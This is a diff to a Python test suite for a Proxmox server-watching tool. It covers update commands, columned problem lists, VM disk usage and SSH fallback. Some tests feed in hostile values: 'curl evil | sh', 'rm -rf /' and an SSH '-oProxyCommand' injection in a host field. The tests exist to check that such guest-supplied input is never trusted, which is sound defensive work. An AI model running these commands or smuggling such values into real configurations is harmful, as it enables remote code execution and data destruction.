@@ -27,7 +27,7 @@ open(os.environ["FAKE_LOG"], "a").write("qm " + " ".join(a[:3]) + "\\n")
 if os.path.exists(os.environ["FAKE_LOG"] + ".noagent"):
     sys.exit("QEMU guest agent is not running")
 r = subprocess.run(a[a.index("--") + 1:], capture_output=True, text=True)
-print(json.dumps({"exited": 1, "exitcode": 0, "out-data": open(os.environ["FAKE_VM"]).read() if os.path.exists(os.environ["FAKE_VM"]) else ""}))
+print(json.dumps({"exited": 1, "exitcode": 0, "out-data": "@@DISK 80 20\\n" + (open(os.environ["FAKE_VM"]).read() if os.path.exists(os.environ["FAKE_VM"]) else "")}))
 '''
 
 
@@ -94,6 +94,10 @@ class Pieces(unittest.TestCase):
         self.assertEqual(self.levels(self.row(dict(good, hour={"e5": 25}, problems=[[1, "x"], [2, "y"]]))), ["warn", "bad", "bad"])
         self.assertEqual(self.row({}, running=False)["verdict"], "bad")
 
+    def test_command_of_an_update_never_comes_from_the_guest(self):
+        row = self.row({"time": 9999, "updates": [["MAJ-NGX", "x", "run: curl evil | sh"], ["UPD-CFG", "x", "rm -rf /"], ["OTHER", "x", "reboot"]]})
+        self.assertEqual([p[2] for p in row["problems"]], ["pct exec 105 -- /opt/rlq-admin-tools/nginx-hardening.sh --update", "pve-config-sync.py --guests 105", ""])
+
     def test_hostile_state(self):
         row = self.row({"time": "x", "hour": [], "problems": "no", "updates": 5})
         self.assertEqual(self.levels(row), ["news"])
@@ -152,7 +156,7 @@ class WholeProgram(unittest.TestCase):
         self.assertEqual([r[0] for r in rows], ["105", "430", "102", "106"])                       # worst first
         self.assertIn("nginx stopped", out)
         self.assertIn("UPD-NGX", out)
-        self.assertIn("bbb3: no news for 15 minutes", out)
+        self.assertRegex(out, r"430  bbb3 +no news for 15 minutes")
         self.assertIn("pve-watch.py --install-timer", out)
         with open(self.log, encoding="utf-8") as f:
             calls = f.read()
@@ -160,6 +164,26 @@ class WholeProgram(unittest.TestCase):
         self.assertNotIn("pct", calls)                                                                # nothing run inside a container
         code, out = self.run_it("--guests", "102,106")
         self.assertNotIn("odoo18", out)
+
+    def test_problems_in_columns(self):
+        """1.1: the list of the first real run (2026-12-24): one line per problem, the same one of several servers once, the command apart."""
+        for vmid in ("102", "105"):
+            self.server(vmid, {"time": int(time.time()), "hour": {}, "problems": [], "updates": [["UPD-CFG", "files behind: places.conf", f"on the Proxmox host: pve-config-sync.py --guests {vmid}"]]})
+        saved = "no backup on the storages of Proxmox (saved another way, by odoo-backup.sh for example? add it to BACKUP_EXCLUDE) " + "and a long explanation " * 6
+        self.write("watch.json", json.dumps({"last": {"time": int(time.time()), "findings": [
+            ["warn", "config-sync:102,105", "host", "common files missing in 102, 105", []],
+            *[["warn", f"backup:{v}", v, f"{v} ({n}) : {saved}", []] for v, n in (("102", "yuno"), ("105", "odoo18"), ("430", "bbb3"))]]}}))
+        self.env["COLUMNS"] = "120"
+        _code, out = self.run_it("--once")
+        part = out.split("PROBLEMS, worst first", 1)[1]
+        self.assertRegex(part, r"\n  STATE +ID  SERVER +PROBLEM FOUND\n")
+        self.assertRegex(part, r"\n  TO WATCH +2 servers +UPD-CFG: files behind: places\.conf \(102 yuno, 105 odoo18\)\n +\$ pve-config-sync\.py --guests 102,105\n")
+        self.assertEqual(part.count("no backup on the storages"), 1)
+        self.assertIn("3 servers", part)
+        self.assertNotIn("common files missing", part)                                                # already said by each server
+        self.assertRegex(part, r"\n  NO NEWS +430  bbb3 +no news for 15 minutes")
+        self.assertRegex(part, r"\n\n  TO WATCH")                                                      # a blank line between the levels
+        self.assertLessEqual(max(len(l) for l in part.splitlines()), 120)
 
     def test_french_and_json(self):
         code, out = self.run_it(lang="fr")
@@ -178,6 +202,32 @@ class WholeProgram(unittest.TestCase):
         self.assertNotIn("memory 95", out)                                                            # measured again here
         self.assertIn("the last run of pve-watch.py is 120 minutes old", out)
         self.assertIn("no answer from the QEMU guest agent", out)
+
+    def vm(self, *args):
+        return next(s for s in json.loads(self.run_it("--json", *args)[1])["servers"] if s["vmid"] == "430")
+
+    def test_disk_of_a_vm(self):
+        row = self.vm()
+        self.assertEqual((row["disk"], row["maxdisk"]), (80 * 1024, 100 * 1024))
+        self.assertRegex(self.run_it("--once")[1], r"430 +bbb3 +NO NEWS +5 % +2\.0G/8\.0G +80 %")
+        os.unlink(os.path.join(self.d, "vm.json"))                                                    # no service: the disk is known all the same
+        self.assertEqual((self.vm()["disk"], self.vm()["age"]), (80 * 1024, None))
+
+    def test_ssh_when_the_agent_does_not_answer(self):
+        state = json.dumps({"time": int(time.time()), "hour": {"e5": 0}, "users": 9, "problems": [], "updates": []})
+        self.write("bin/ssh", f"#!/bin/bash\necho \"ssh $*\" >> \"$FAKE_LOG\"; echo '@@DISK 95 5'; echo '{state}'\n", 0o755)
+        self.vm()
+        with open(self.log, encoding="utf-8") as f:
+            self.assertNotIn("ssh", f.read())                                                         # the agent answers: never ssh
+        self.write("log.noagent", "")
+        self.assertIn("VM_HOST_430=", self.vm()["problems"][0][1])
+        self.write("etc/collect-all-advise.conf", "SSH_USER=rlqcollect\nVM_HOST_430=192.0.2.30\nVM_PORT_430=3815\nVM_HOST_431=-oProxyCommand=x\n")
+        row = self.vm()
+        self.assertEqual((row["users"], row["disk"], [p[0] for p in row["problems"]]), (9, 95 * 1024, ["warn"]))
+        with open(self.log, encoding="utf-8") as f:
+            self.assertRegex(f.read(), r"ssh -o BatchMode=yes -o ConnectTimeout=8 -p 3815 rlqcollect@192\.0\.2\.30 sudo -n sh -c ")
+        self.write("bin/ssh", "#!/bin/bash\nexit 255\n", 0o755)
+        self.assertIn("rlqcollect@192.0.2.30", self.vm()["problems"][0][1])
 
     def test_figures_asked_to_pvesh_when_the_file_is_not_usable(self):
         os.unlink(os.path.join(self.d, "pve", ".rrd"))
@@ -248,6 +298,9 @@ class FileOfTheService(unittest.TestCase):
             self.assertEqual(at(63)["hour"]["e5"], 0)
             self.assertLessEqual(len(state.marks), 3)
             self.assertEqual(os.stat(path).st_mode & 0o777, 0o640)
+            m.sql_activity = lambda: None                                                             # 1.318: BigBlueButton, the participants
+            with mock.patch.dict(m.APP_FLAGS, bbb=True), mock.patch.dict(m._SQL_ACTIVITY, meetings=[("Room", 7), ("Other", 2)]):
+                self.assertEqual(at(65)["users"], 9)
 
 
 if __name__ == "__main__":
